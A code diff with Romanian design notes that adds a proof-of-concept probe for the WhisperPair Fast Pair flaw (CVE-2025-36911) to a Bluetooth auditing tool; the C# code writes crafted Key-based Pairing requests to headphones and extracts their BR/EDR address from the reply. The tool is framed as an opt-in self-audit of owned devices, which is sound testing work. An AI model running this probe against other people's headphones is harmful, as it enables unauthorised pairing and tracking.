@@ -331,6 +331,624 @@ public static class KeyBasedPairingProber
 - **Rămâne deschis după răspunsul Qwen:** sursa reproductibilă a cheilor Anti-Spoofing pentru Philips TAT3509; comportamentul WinRT când dispozitivul e deja conectat la PC și interpretarea unui `AccessDenied` la scriere (imun vs. ocupat); validarea layout-ului celor 16 octeți și a nonce-ului contra paperului și a PoC-urilor KU Leuven / `aalex954` / `Bazskillz`; dacă simplul răspuns la scriere e suficient ca dovadă sau e necesar și pasul de passkey/BR-EDR.
 - **De verificat pe Windows înainte de cod:** dacă `BluetoothLEAdvertisementWatcher` mai raportează un dispozitiv conectat la PC și dacă `WriteValueAsync` pe `FE2C1234` e permis fără bonding. Aceste observații se adaugă în OUTPUT, nu în plan.
 
+## 5. Implementare PoC WhisperPair (RAW Key-based Pairing)
+
+> **Stare:** cod scris pe `cod_test`, **nu** încă rulat pe Windows. OUTPUT-ul real se adaugă în `flux.md` doar după ce utilizatorul trimite rularea. Logica de builder/parser a fost verificată separat printr-un mirror Python (13 verificări OK), dar compilarea C# și testul pe hardware rămân pe Windows (`dotnet` nu există în mediul Linux de lucru).
+
+### 5.1 Decizie față de planul §4
+
+Cheia Anti-Spoofing rămâne blocaj pentru varianta criptată din paper. PoC-urile publice (`Bazskillz/WhisperPair-PoC`, `aalex954/whisperpair-poc-tool`) arată însă că multe dispozitive vulnerabile acceptă cereri **RAW**, fără cheie publică și fără ECDH. Am implementat întâi această cale:
+
+- cerere de 16 octeți: `[0x00][flags][adresa Provider x6][salt x8]`;
+- flags: `0x11` (RAW), `0x0A` (retroactiv), `0x10` (răspuns extins);
+- răspunsul poate veni în clar, criptat cu `salt||0000000000000000`, sau cu adresa BR/EDR în alt offset.
+
+Varianta cu ECDH + Anti-Spoofing rămâne documentată în §4 și **nu** e implementată.
+
+### 5.2 Fișiere noi / modificate
+
+| Fișier | Rol |
+|---|---|
+| `ActiveDetection/FastPairCrypto.cs` | `DeriveSessionKeyFromX` (SHA-256 pe coordonata x, 16 octeți), `EncryptBlock` / `DecryptBlock` AES-128-ECB |
+| `ActiveDetection/KeyBasedPairingProber.cs` | conectare GATT retry, abonare la notificări `0xFE2C1234`, 4 strategii RAW, parsare răspuns, `WhisperPairResult` |
+| `ActiveDetection/WhisperPairSelfTest.cs` | teste deterministe fără hardware (layout cerere, parse răspuns, vector NIST AES) |
+| `Models/ScanOptions.cs` | flag `--whisper-poc[=< MAC >]` și `--whisper-selftest` |
+| `Models/BluetoothDeviceRecord.cs` | flag nou `WhisperPairActiveConfirmed` |
+| `Analysis/ReconEngine.cs` | confirmarea activă devine semnal și ridică `WHISPERPAIR-GFPS` la `Probabil` |
+| `Program.cs` | blocul 5: rulează PoC-ul doar cu țintă explicită, salvează istoricul și rerulează triajul |
+
+Nu se face: pairing BR/EDR, scriere Account Key, sunet/"ring", întreruperea conexiunii curente. Modul e **opt-in** și necesită filtru MAC.
+
+"\alpha01\ActiveDetection\FastPairCrypto.cs"
+```csharp
+using System;
+using System.Security.Cryptography;
+
+namespace BluetoothAuditor;
+
+/// <summary>
+/// Helperi cripto folosiți de PoC-ul WhisperPair.
+///
+/// Implementare deliberat limitată: conține doar derivarea cheii de sesiune și
+/// AES-128-ECB pe un singur bloc. Generarea perechii ECDH și obținerea cheii
+/// publice Anti-Spoofing rămân în plan (vezi flux.md §4), deoarece strategiile
+/// RAW testate aici nu folosesc cheia publică.
+/// </summary>
+public static class FastPairCrypto
+{
+    /// <summary>
+    /// Conform specificației Fast Pair: cheia AES de 128 de biți este
+    /// SHA-256(coordonata x a secretului ECDH), trunchiat la 16 octeți.
+    /// </summary>
+    public static byte[] DeriveSessionKeyFromX(byte[] xCoordinate)
+    {
+        ArgumentNullException.ThrowIfNull(xCoordinate);
+
+        byte[] hash = SHA256.HashData(xCoordinate);
+        byte[] key = new byte[16];
+        Array.Copy(hash, key, 16);
+        return key;
+    }
+
+    /// <summary>AES-128-ECB, exact un bloc de 16 octeți, fără padding.</summary>
+    public static byte[] EncryptBlock(byte[] key, byte[] block)
+    {
+        ValidateBlock(key, block);
+        using Aes aes = Aes.Create();
+        aes.Mode = CipherMode.ECB;
+        aes.Padding = PaddingMode.None;
+        aes.Key = key;
+        return aes.EncryptEcb(block, PaddingMode.None);
+    }
+
+    /// <summary>AES-128-ECB, exact un bloc de 16 octeți, fără padding.</summary>
+    public static byte[] DecryptBlock(byte[] key, byte[] block)
+    {
+        ValidateBlock(key, block);
+        using Aes aes = Aes.Create();
+        aes.Mode = CipherMode.ECB;
+        aes.Padding = PaddingMode.None;
+        aes.Key = key;
+        return aes.DecryptEcb(block, PaddingMode.None);
+    }
+
+    private static void ValidateBlock(byte[] key, byte[] block)
+    {
+        ArgumentNullException.ThrowIfNull(key);
+        ArgumentNullException.ThrowIfNull(block);
+        if (key.Length != 16)
+            throw new ArgumentException("Cheia AES trebuie să aibă exact 16 octeți.", nameof(key));
+        if (block.Length != 16)
+            throw new ArgumentException("Blocul AES trebuie să aibă exact 16 octeți.", nameof(block));
+    }
+}
+```
+
+"\alpha01\ActiveDetection\KeyBasedPairingProber.cs"
+```csharp
+using System;
+using System.Collections.Generic;
+using System.Globalization;
+using System.Linq;
+using System.Runtime.InteropServices.WindowsRuntime;
+using System.Security.Cryptography;
+using System.Threading;
+using System.Threading.Tasks;
+using Windows.Devices.Bluetooth;
+using Windows.Devices.Bluetooth.GenericAttributeProfile;
+
+namespace BluetoothAuditor;
+
+/// <summary>
+/// Strategii de cerere Key-based Pairing (0xFE2C1234) testate de PoC-urile publice.
+/// Varianta RAW nu conține cheia publică Anti-Spoofing, deci nu depinde de
+/// baza de date Google (blocajul din planul inițial).
+/// </summary>
+public enum WhisperPairStrategy
+{
+    RawKbp,         // 0x00 0x11 | adresă | salt(8) - cea mai comună implementare vulnerabilă
+    RawWithSeeker,  // 0x00 0x11 | adresă | adresă seeker(6) | salt(2)
+    Retroactive,    // 0x00 0x0A | adresă | seeker(6) | salt(2)
+    Extended        // 0x00 0x10 | adresă | salt(8) - răspuns extins
+}
+
+public sealed class WhisperPairResult
+{
+    public string TargetMac { get; set; } = string.Empty;
+    public bool Connected { get; set; }
+    public bool ServiceFound { get; set; }
+    public bool WriteAccepted { get; set; }
+    public bool ProviderReplied { get; set; }
+    public bool IsVulnerable => ProviderReplied;
+    public string? BrEdrAddressObserved { get; set; }
+    public string? StrategyUsed { get; set; }
+    public List<string> Notifications { get; } = new();
+    public List<string> Attempts { get; } = new();
+    public string Evidence { get; set; } = string.Empty;
+}
+
+/// <summary>
+/// PoC **non-invaziv** pentru CVE-2025-36911: scrie o cerere Key-based Pairing
+/// și așteaptă notificarea de răspuns. Nu face pairing BR/EDR, nu scrie Account
+/// Key, nu declanșează sunet și nu întrerupe conexiunea curentă a utilizatorului.
+///
+/// Utilizare autorizată, doar pe dispozitive proprii.
+/// </summary>
+public static class KeyBasedPairingProber
+{
+    private const string FastPairServiceMarker = "fe2c";
+    private const string KeyBasedPairingUuid = "fe2c1234";
+
+    /// <summary>
+    /// Construiește cererea de 16 octeți și secretul folosit la decriptarea
+    /// răspunsului (salt-ul completat cu zerouri, conform PoC-urilor publice).
+    /// </summary>
+    public static (byte[] Request, byte[] SharedSecret) BuildRequest(
+        WhisperPairStrategy strategy,
+        string targetMac,
+        string? seekerMac = null)
+    {
+        byte[] target = ParseMac(targetMac);
+
+        byte flags = strategy switch
+        {
+            WhisperPairStrategy.RawKbp or WhisperPairStrategy.RawWithSeeker => 0x11,
+            WhisperPairStrategy.Retroactive => 0x0A,
+            WhisperPairStrategy.Extended => 0x10,
+            _ => throw new ArgumentOutOfRangeException(nameof(strategy))
+        };
+
+        byte[] request = new byte[16];
+        request[0] = 0x00; // KEY_BASED_PAIRING_REQUEST
+        request[1] = flags;
+        Array.Copy(target, 0, request, 2, 6);
+
+        if (strategy == WhisperPairStrategy.RawWithSeeker || strategy == WhisperPairStrategy.Retroactive)
+        {
+            byte[] seeker = string.IsNullOrWhiteSpace(seekerMac)
+                ? new byte[6]
+                : ParseMac(seekerMac);
+            Array.Copy(seeker, 0, request, 8, 6);
+            byte[] salt2 = RandomNumberGenerator.GetBytes(2);
+            Array.Copy(salt2, 0, request, 14, 2);
+            return (request, RandomNumberGenerator.GetBytes(16));
+        }
+
+        byte[] salt8 = RandomNumberGenerator.GetBytes(8);
+        Array.Copy(salt8, 0, request, 8, 8);
+        byte[] sharedSecret = new byte[16];
+        Array.Copy(salt8, 0, sharedSecret, 0, 8);
+        return (request, sharedSecret);
+    }
+
+    /// <summary>
+    /// Extrage adresa BR/EDR din notificare: răspuns standard, răspuns extins,
+    /// variantă criptată cu secretulPartajat sau pattern valid de MAC.
+    /// </summary>
+    public static string? ParseProviderAddress(byte[] data, byte[]? sharedSecret = null)
+    {
+        if (data == null || data.Length < 7)
+            return null;
+
+        if (data[0] == 0x01)
+        {
+            string? addr = FormatMac(data, 1);
+            if (IsPlausibleMac(addr)) return addr;
+        }
+
+        if (data[0] == 0x02 && data.Length >= 9 && data[2] >= 1)
+        {
+            string? addr = FormatMac(data, 3);
+            if (IsPlausibleMac(addr)) return addr;
+        }
+
+        if (sharedSecret != null && sharedSecret.Length == 16 && data.Length == 16)
+        {
+            try
+            {
+                byte[] plain = FastPairCrypto.DecryptBlock(sharedSecret, data);
+                if (plain[0] == 0x01)
+                {
+                    string? addr = FormatMac(plain, 1);
+                    if (IsPlausibleMac(addr)) return addr;
+                }
+            }
+            catch (CryptographicException)
+            {
+                // Răspunsul nu e criptat cu acest secret; se continuă cu scanarea.
+            }
+        }
+
+        for (int offset = 0; offset <= data.Length - 6; offset++)
+        {
+            string? addr = FormatMac(data, offset);
+            if (IsPlausibleMac(addr)) return addr;
+        }
+
+        return null;
+    }
+
+    /// <summary>
+    /// Rulează scenariul pe o țintă explicită. Nu verifică pairing mode-ul:
+    /// exact asta este obiectul testului (CVE-2025-36911).
+    /// </summary>
+    public static async Task<WhisperPairResult> ExecuteAsync(
+        BluetoothDeviceRecord record,
+        int timeoutSeconds = 15,
+        int maxRetries = 3,
+        int responseTimeoutSeconds = 5,
+        CancellationToken ct = default)
+    {
+        var result = new WhisperPairResult { TargetMac = record.MacAddress };
+
+        if (!ulong.TryParse(record.MacAddress, NumberStyles.HexNumber,
+                CultureInfo.InvariantCulture, out ulong btAddress))
+        {
+            result.Evidence = "MAC invalid în înregistrare.";
+            return result;
+        }
+
+        BluetoothAddressType addressType =
+            string.Equals(record.Advertisement?.AddressKind, "Public", StringComparison.OrdinalIgnoreCase)
+                ? BluetoothAddressType.Public
+                : BluetoothAddressType.Random;
+
+        Console.WriteLine($"  -> [WHISPER-POC] Conectare BLE la {record.MacAddress} ({addressType})...");
+
+        BluetoothLEDevice? device = null;
+        for (int attempt = 1; attempt <= maxRetries; attempt++)
+        {
+            ct.ThrowIfCancellationRequested();
+            try
+            {
+                var connectTask = BluetoothLEDevice.FromBluetoothAddressAsync(btAddress, addressType).AsTask();
+                var timeoutTask = Task.Delay(TimeSpan.FromSeconds(timeoutSeconds), ct);
+                var finished = await Task.WhenAny(connectTask, timeoutTask);
+
+                if (finished == timeoutTask)
+                {
+                    result.Attempts.Add($"conectare {attempt}/{maxRetries}: timeout {timeoutSeconds}s");
+                    continue;
+                }
+
+                device = await connectTask;
+                if (device != null)
+                {
+                    result.Connected = true;
+                    result.Attempts.Add($"conectare {attempt}/{maxRetries}: OK");
+                    break;
+                }
+            }
+            catch (Exception ex)
+            {
+                result.Attempts.Add($"conectare {attempt}/{maxRetries}: {ex.Message}");
+            }
+
+            if (attempt < maxRetries)
+                await Task.Delay(2000, ct);
+        }
+
+        if (device == null)
+        {
+            result.Evidence = "Conectarea GATT a eșuat; nu s-a putut testa Key-based Pairing.";
+            foreach (string attempt in result.Attempts)
+                Console.WriteLine($"  -> [WHISPER-POC] {attempt}");
+            return result;
+        }
+
+        using (device)
+        {
+            GattDeviceServicesResult? services = null;
+            for (int attempt = 1; attempt <= maxRetries; attempt++)
+            {
+                try
+                {
+                    services = await device.GetGattServicesAsync(BluetoothCacheMode.Uncached);
+                    if (services.Status == GattCommunicationStatus.Success)
+                        break;
+                    result.Attempts.Add($"enumerare {attempt}/{maxRetries}: {services.Status}");
+                }
+                catch (Exception ex)
+                {
+                    result.Attempts.Add($"enumerare {attempt}/{maxRetries}: {ex.Message}");
+                }
+                if (attempt < maxRetries)
+                    await Task.Delay(1500, ct);
+            }
+
+            if (services == null || services.Status != GattCommunicationStatus.Success)
+            {
+                result.Evidence = "Enumerarea serviciilor GATT a eșuat.";
+                return result;
+            }
+
+            using var fastPairService = services.Services.FirstOrDefault(s =>
+                s.Uuid.ToString().Contains(FastPairServiceMarker, StringComparison.OrdinalIgnoreCase));
+
+            if (fastPairService == null)
+            {
+                result.Evidence = "Serviciul 0xFE2C nu e expus prin GATT; ținta nu e testabilă prin această metodă.";
+                return result;
+            }
+            result.ServiceFound = true;
+
+            var charsResult = await fastPairService.GetCharacteristicsAsync(BluetoothCacheMode.Uncached);
+            if (charsResult.Status != GattCommunicationStatus.Success)
+            {
+                result.Evidence = $"Enumerarea caracteristicilor 0xFE2C a eșuat: {charsResult.Status}";
+                return result;
+            }
+
+            var characteristic = charsResult.Characteristics.FirstOrDefault(c =>
+                c.Uuid.ToString().Contains(KeyBasedPairingUuid, StringComparison.OrdinalIgnoreCase)) ??
+                charsResult.Characteristics.FirstOrDefault(c =>
+                    c.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Write) ||
+                    c.CharacteristicProperties.HasFlag(GattCharacteristicProperties.WriteWithoutResponse));
+
+            if (characteristic == null)
+            {
+                result.Evidence = "Caracteristica Key-based Pairing (0xFE2C1234) nu e prezentă.";
+                return result;
+            }
+
+            bool canWrite =
+                characteristic.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Write) ||
+                characteristic.CharacteristicProperties.HasFlag(GattCharacteristicProperties.WriteWithoutResponse);
+            bool canNotify =
+                characteristic.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Notify) ||
+                characteristic.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Indicate);
+
+            if (!canWrite || !canNotify)
+            {
+                result.Evidence = $"Caracteristica {characteristic.Uuid} nu permite scriere + notificare " +
+                                  $"(write={canWrite}, notify={canNotify}).";
+                return result;
+            }
+
+            TaskCompletionSource<byte[]> pending =
+                new(TaskCreationOptions.RunContinuationsAsynchronously);
+
+            void OnValueChanged(GattCharacteristic sender, GattValueChangedEventArgs args)
+            {
+                try
+                {
+                    byte[] payload = args.CharacteristicValue.ToArray();
+                    string hex = Convert.ToHexString(payload);
+                    result.Notifications.Add(hex);
+                    Console.WriteLine($"  -> [WHISPER-POC] Notificare ({payload.Length} octeți): {hex}");
+                    pending.TrySetResult(payload);
+                }
+                catch (Exception ex)
+                {
+                    pending.TrySetException(ex);
+                }
+            }
+
+            characteristic.ValueChanged += OnValueChanged;
+            try
+            {
+                var cccd = await characteristic.WriteClientCharacteristicConfigurationDescriptorAsync(
+                    GattClientCharacteristicConfigurationDescriptorValue.Notify);
+
+                if (cccd != GattCommunicationStatus.Success)
+                {
+                    result.Evidence = $"Activarea notificărilor pe 0xFE2C1234 a eșuat: {cccd}";
+                    return result;
+                }
+
+                WhisperPairStrategy[] strategies =
+                {
+                    WhisperPairStrategy.RawKbp,
+                    WhisperPairStrategy.Retroactive,
+                    WhisperPairStrategy.Extended,
+                    WhisperPairStrategy.RawWithSeeker
+                };
+
+                foreach (var strategy in strategies)
+                {
+                    ct.ThrowIfCancellationRequested();
+                    pending = new TaskCompletionSource<byte[]>(TaskCreationOptions.RunContinuationsAsynchronously);
+
+                    var (request, sharedSecret) = BuildRequest(strategy, record.MacAddress);
+                    string hexRequest = Convert.ToHexString(request);
+                    Console.WriteLine($"  -> [WHISPER-POC] {strategy}: scriere {hexRequest}");
+
+                    GattCommunicationStatus writeStatus;
+                    try
+                    {
+                        writeStatus = await characteristic.WriteValueAsync(
+                            request.AsBuffer(), GattWriteOption.WriteWithResponse);
+                    }
+                    catch (Exception ex)
+                    {
+                        result.Attempts.Add($"{strategy}: excepție la scriere: {ex.Message}");
+                        continue;
+                    }
+
+                    if (writeStatus != GattCommunicationStatus.Success)
+                    {
+                        result.Attempts.Add($"{strategy}: scriere refuzată ({writeStatus})");
+                        continue;
+                    }
+
+                    result.WriteAccepted = true;
+                    result.Attempts.Add($"{strategy}: scriere acceptată");
+
+                    var responseTask = await Task.WhenAny(
+                        pending.Task,
+                        Task.Delay(TimeSpan.FromSeconds(responseTimeoutSeconds), ct));
+
+                    if (responseTask != pending.Task)
+                    {
+                        result.Attempts.Add($"{strategy}: fără răspuns în {responseTimeoutSeconds}s");
+                        continue;
+                    }
+
+                    byte[] response = await pending.Task;
+                    result.ProviderReplied = true;
+                    result.StrategyUsed = strategy.ToString();
+                    result.BrEdrAddressObserved = ParseProviderAddress(response, sharedSecret);
+                    result.Evidence = string.IsNullOrEmpty(result.BrEdrAddressObserved)
+                        ? $"Providerul a răspuns la {strategy}, dar adresa BR/EDR nu a putut fi extrasă."
+                        : $"Providerul a răspuns la {strategy} fără pairing mode; adresă BR/EDR: {result.BrEdrAddressObserved}.";
+                    Console.WriteLine($"  -> [!] {result.Evidence}");
+                    break;
+                }
+
+                if (!result.ProviderReplied)
+                {
+                    result.Evidence = result.WriteAccepted
+                        ? "Scrierea a fost acceptată, dar Providerul nu a răspuns; nu declarăm vulnerabilitate."
+                        : "Nicio strategie nu a fost acceptată la scriere; ținta pare să enforce-uiască regula.";
+                }
+            }
+            finally
+            {
+                characteristic.ValueChanged -= OnValueChanged;
+            }
+        }
+
+        foreach (string attempt in result.Attempts)
+            Console.WriteLine($"  -> [WHISPER-POC] {attempt}");
+
+        return result;
+    }
+
+    private static byte[] ParseMac(string mac)
+    {
+        string hex = new string(mac.Where(Uri.IsHexDigit).ToArray()).ToUpperInvariant();
+        if (hex.Length != 12)
+            throw new ArgumentException($"Adresa MAC trebuie să aibă 12 cifre hex: '{mac}'.", nameof(mac));
+        return Convert.FromHexString(hex);
+    }
+
+    private static string? FormatMac(byte[] data, int offset)
+    {
+        if (offset < 0 || offset + 6 > data.Length)
+            return null;
+        return string.Join(":", data.Skip(offset).Take(6).Select(b => b.ToString("X2", CultureInfo.InvariantCulture)));
+    }
+
+    private static bool IsPlausibleMac(string? mac)
+    {
+        if (string.IsNullOrWhiteSpace(mac))
+            return false;
+        if (mac is "00:00:00:00:00:00" or "FF:FF:FF:FF:FF:FF")
+            return false;
+        return mac.Split(':').Length == 6;
+    }
+}
+```
+
+"\alpha01\ActiveDetection\WhisperPairSelfTest.cs"
+```csharp
+using System;
+using System.Collections.Generic;
+using System.Security.Cryptography;
+
+namespace BluetoothAuditor;
+
+/// <summary>
+/// Teste deterministe, fără hardware, pentru builder-ul de cereri și parserul
+/// de răspuns. Se rulează cu --whisper-selftest pe Windows (dotnet run).
+/// </summary>
+public static class WhisperPairSelfTest
+{
+    public static IReadOnlyList<string> Run()
+    {
+        var results = new List<string>();
+
+        // Extracted 16-byte request: [type][flags][provider BLE addr x6][salt x8]
+        var (raw, rawSecret) = KeyBasedPairingProber.BuildRequest(
+            WhisperPairStrategy.RawKbp, "C4:02:2C:E2:AD:64");
+
+        Check(results, "RAW.request.length", raw.Length == 16);
+        Check(results, "RAW.type", raw[0] == 0x00);
+        Check(results, "RAW.flags", raw[1] == 0x11);
+        Check(results, "RAW.address", Convert.ToHexString(raw, 2, 6) == "C4022CE2AD64");
+        Check(results, "RAW.salt.is.nonzero", Convert.ToHexString(raw, 8, 8) != "0000000000000000");
+        Check(results, "RAW.secret.padding", Convert.ToHexString(rawSecret, 8, 8) == "0000000000000000");
+
+        var (retro, retroSecret) = KeyBasedPairingProber.BuildRequest(
+            WhisperPairStrategy.Retroactive, "C4022CE2AD64", "112233445566");
+        Check(results, "RETRO.flags", retro[1] == 0x0A);
+        Check(results, "RETRO.seeker", Convert.ToHexString(retro, 8, 6) == "112233445566");
+        Check(results, "RETRO.secret.length", retroSecret.Length == 16);
+
+        var (extended, _) = KeyBasedPairingProber.BuildRequest(
+            WhisperPairStrategy.Extended, "C4022CE2AD64");
+        Check(results, "EXT.flags", extended[1] == 0x10);
+
+        // Răspuns standard: [0x01][BR/EDR addr x6]
+        byte[] standard = Convert.FromHexString("01A457A0DA601D000000000000000000");
+        Check(results, "parse.standard",
+            KeyBasedPairingProber.ParseProviderAddress(standard) == "A4:57:A0:DA:60:1D");
+
+        // Răspuns extins: [0x02][?][count=1][BR/EDR addr x6]
+        byte[] ext = Convert.FromHexString("0200011122334455660000000000");
+        Check(results, "parse.extended",
+            KeyBasedPairingProber.ParseProviderAddress(ext) == "11:22:33:44:55:66");
+
+        // Răspuns criptat: AES-128-ECB(salt||0000...) peste răspunsul standard.
+        byte[] plain = Convert.FromHexString("01A457A0DA601D000000000000000000");
+        byte[] cipher = FastPairCrypto.EncryptBlock(rawSecret, plain);
+        Check(results, "parse.encrypted",
+            KeyBasedPairingProber.ParseProviderAddress(cipher, rawSecret) == "A4:57:A0:DA:60:1D");
+
+        // Vector NIST AES-128-ECB.
+        byte[] nistKey = Convert.FromHexString("000102030405060708090A0B0C0D0E0F");
+        byte[] nistPlain = Convert.FromHexString("00112233445566778899AABBCCDDEEFF");
+        byte[] nistCipher = Convert.FromHexString("69C4E0D86A7B0430D8CDB78070B4C55A");
+        Check(results, "aes.nist.vector",
+            Convert.ToHexString(FastPairCrypto.EncryptBlock(nistKey, nistPlain)) == Convert.ToHexString(nistCipher));
+        Check(results, "aes.roundtrip",
+            Convert.ToHexString(FastPairCrypto.DecryptBlock(nistKey, nistCipher)) == Convert.ToHexString(nistPlain));
+
+        // Derivarea cheii: SHA-256(x)[0..15].
+        byte[] x = Convert.FromHexString("01020304");
+        byte[] expectedKey = SHA256.HashData(x).AsSpan(0, 16).ToArray();
+        Check(results, "crypto.session.key",
+            Convert.ToHexString(FastPairCrypto.DeriveSessionKeyFromX(x)) == Convert.ToHexString(expectedKey));
+
+        return results;
+    }
+
+    private static void Check(List<string> results, string name, bool ok)
+    {
+        results.Add($"{(ok ? "OK  " : "FAIL")} {name}");
+    }
+}
+```
+
+### 5.3 Comenzi de test (pe Windows)
+
+```text
+dotnet run -- --whisper-selftest
+dotnet run -- --no-scan --whisper-poc=C4022CE2AD64
+dotnet run -- --scan=10 --debug --whisper-poc=C4022CE2AD64
+```
+
+Prima comandă nu atinge Bluetooth-ul: tipărește `OK/FAIL` pentru fiecare verificare. Conexiunea reală se face doar în comenzile 2–3.
+
+### 5.4 Întrebări despre testarea pe căști conectate la laptop
+
+**„Dacă sunt conectate la laptop, e o problemă?”** Depinde de transport. Căștile dual-mode au adresă BR/EDR (audio) și adresă BLE separată (Fast Pair). Un link audio BR/EDR activ **nu** blochează automat GATT-ul BLE — exact aici arată paperul că atacul funcționează. Dar dacă Windows are deja o conexiune **GATT** cu aceeași adresă BLE (de ex. aplicația producătorului), `FromBluetoothAddressAsync` poate eșua cu `Unreachable` / `AccessDenied`. De verificat în OUTPUT.
+
+**„Să le dau forgot și să le pun în pairing?”** Nu pentru acest test. Punerea în pairing mode schimbă advertisingul (3 octeți = Model ID), dar PoC-ul RAW tocmai testează comportamentul **în afara** pairing mode. `forgot` e util doar dacă vrei să vezi Model ID-ul în scanarea pasivă, nu pentru confirmare.
+
+**„Să le conectez la telefon?”** Da, scenariul din paper e „conectate la telefon, nu în pairing mode”. E cel mai bun test pozitiv. Alternativ, lasă-le conectate la laptop doar pe BR/EDR (audio) și vezi dacă GATT-ul BLE răspunde.
+
+**„Pot face MitM cu antenna de la laptop?”** Nu cu o singură antenă. Adapterul Bluetooth al laptopului e un radio single-link: poate fi seeker sau sniff-er, nu poate intercepta simultan legătura dintre telefon și căști. Pentru adevărat MitM ar fi nevoie de două radio-uri și firmware BlueZ modificat — în afara scopului. PoC-ul nostru nu e MitM: vorbește direct cu Providerul pe BLE GATT.
+
+**„Trebuie nRF52840 / dongle specializat?”** Nu pentru acest test: adapterul Windows existent e suficient pentru GATT central. nRF52840 e util pentru **sniffing pasiv** (nRF Sniffer) sau când vrei să vezi advertisingul curent fără Windows; nu e necesar pentru scrierea `0xFE2C1234`. Un VM Linux + dongle USB ar fi util doar dacă WinRT refuză scrierea/notify-ul sau pentru pașii BR/EDR din §4 (în afara scopului).
+
+### 5.5 Așteptări realiste la rezultat
+
+- `Notificare ...` + `Providerul a răspuns ...` → dovadă de bypass; `WHISPERPAIR-GFPS` urcă la `Probabil`.
+- `Scriere refuzată (AccessDenied/ProtectionError)` → ținta pare să enforce-uiască regula sau e ocupată; **nu** declarăm vulnerabil.
+- `Conectarea GATT a eșuat / Unreachable` → dispozitivul e probabil deja GATT-conectat, oprit sau advertisingul nu e conectabil; nu înseamnă imun.
+- Lipsă răspuns după toate strategiile → `NOT` vulnerabil **în această configurație**, nu concluzie definitivă.
+
 ---
 
 ## COD
@@ -949,6 +1567,15 @@ if (fastPairModelId != null &&
             strongSignal = true;
         }
 
+        // Dovada activă de la PoC-ul Key-based Pairing e suficientă ca semnal,
+        // chiar dacă scanarea pasivă nu a văzut 0xFE2C / Model ID în acest run.
+        bool whisperPairActiveConfirmed =
+            string.Equals(rule.Id, "WHISPERPAIR-GFPS", StringComparison.OrdinalIgnoreCase) &&
+            rec.Security?.WhisperPairActiveConfirmed == true;
+
+        if (whisperPairActiveConfirmed)
+            matched.Add("Confirmare activă WhisperPair: răspuns la Key-based Pairing (0xFE2C1234)");
+
         if (matched.Count == 0)
             return null;
 
@@ -969,8 +1596,8 @@ if (fastPairModelId != null &&
         // Model ID-ul rămâne semnal puternic pentru triaj, dar nu pentru confirmare,
         // deoarece s-a dovedit instabil (valori diferite pe aceeași cască).
         // ============================================================
-        if (rule.Id == "WHISPERPAIR-GFPS" &&
-            rec.Security?.FastPairUnauthenticatedReadConfirmed == true)
+        if (string.Equals(rule.Id, "WHISPERPAIR-GFPS", StringComparison.OrdinalIgnoreCase) &&
+            (rec.Security?.FastPairUnauthenticatedReadConfirmed == true || whisperPairActiveConfirmed))
         {
             confidence = TriageConfidence.Probabil;
         }
@@ -1679,6 +2306,13 @@ public class PassiveSecurityInfo
     /// de după sondarea activă, fără a se baza pe Model ID (care s-a dovedit instabil).
     /// </summary>
     public bool FastPairUnauthenticatedReadConfirmed { get; set; }
+
+    /// <summary>
+    /// Flag setat de KeyBasedPairingProber când Providerul răspunde la o cerere
+    /// Key-based Pairing (0xFE2C1234) fără pairing mode. Confirmare activă
+    /// WhisperPair (CVE-2025-36911), mai puternică decât citirea neautentificată.
+    /// </summary>
+    public bool WhisperPairActiveConfirmed { get; set; }
 }
 
 public class BluetoothDeviceRecord
@@ -1834,6 +2468,8 @@ public class ScanOptions
     public int ScanSeconds { get; private set; } = 8;
     public bool NoScan { get; private set; }
     public bool ActiveScan { get; private set; }
+    public bool WhisperPoc { get; private set; }
+    public bool WhisperSelfTest { get; private set; }
     public bool Connect { get; private set; }
     public string? ConnectFilter { get; private set; }
     public bool NoPrompt { get; private set; }
@@ -1882,6 +2518,20 @@ public class ScanOptions
                     result.Errors.Add($"Valoare invalidă pentru --scan: '{value}'. Se așteaptă un număr întreg pozitiv.");
             }
             else if (lower == "--active-scan") o.ActiveScan = true;
+            else if (lower == "--whisper-selftest") o.WhisperSelfTest = true;
+            else if (lower == "--whisper-poc")
+            {
+                o.WhisperPoc = true;
+                o.Connect = true;
+            }
+            else if (lower.StartsWith("--whisper-poc="))
+            {
+                o.WhisperPoc = true;
+                o.Connect = true;
+                string value = a[(a.IndexOf('=') + 1)..].Trim();
+                if (!string.IsNullOrEmpty(value))
+                    o.ConnectFilter = value;
+            }
             else if (lower is "--connect")
             {
                 o.Connect = true;
@@ -1966,6 +2616,8 @@ public class ScanOptions
           --no-scan                Sare peste scanarea BLE (analizeaza doar istoricul din devices_db.json).
           --connect[=<filtru>]     Ruleaza triajul pasiv (ReconEngine) si salveaza candidatii in recon_targets.json.
           --active-scan            Ruleaza sondarea activa GATT (enumera serviciile, citeste 0x180A si testeaza 0xFE2C) pe tintele conectabile.
+          --whisper-poc[=<MAC>]    PoC WhisperPair (CVE-2025-36911): scrie Key-based Pairing si citeste raspunsul. DOAR pe dispozitive proprii; necesita filtru MAC.
+          --whisper-selftest       Ruleaza testele deterministe (builder/parser/AES) fara hardware Bluetooth.
           --debug                  Afiseaza detalii suplimentare in timpul scanarii si filtrarii.
 
         Optiuni rezervate (parsate, dar inca nefolosite):
@@ -1977,6 +2629,8 @@ public class ScanOptions
           dotnet run -- --no-scan --connect=2CE2AD64
           dotnet run -- --scan=6 --connect=2CE2AD64 --active-scan
           dotnet run -- --no-scan --connect=D1D32CE2AD64 --active-scan
+          dotnet run -- --whisper-selftest
+          dotnet run -- --scan=10 --whisper-poc=C4022CE2AD64
         """);
     }
 }
@@ -2231,6 +2885,17 @@ public class Program
             return 0;
         }
 
+        if (opts.WhisperSelfTest)
+        {
+            Console.WriteLine("[WHISPER-POC] Teste deterministe (fără hardware Bluetooth):");
+            var testResults = WhisperPairSelfTest.Run();
+            foreach (string line in testResults)
+                Console.WriteLine($"  {line}");
+            int failed = testResults.Count(l => l.StartsWith("FAIL", StringComparison.Ordinal));
+            Console.WriteLine($"[WHISPER-POC] {testResults.Count - failed}/{testResults.Count} teste trecute.");
+            return failed == 0 ? 0 : 1;
+        }
+
         string baseDir = opts.BaseDirectory;
 
         // 1. Verificare dispozitive conectate la laptop -> doar in consola, fara salvare in JSON
@@ -2320,6 +2985,71 @@ public class Program
                     string targetsJson = JsonSerializer.Serialize(candidates, new JsonSerializerOptions { WriteIndented = true });
                     await File.WriteAllTextAsync(targetsPath, targetsJson);
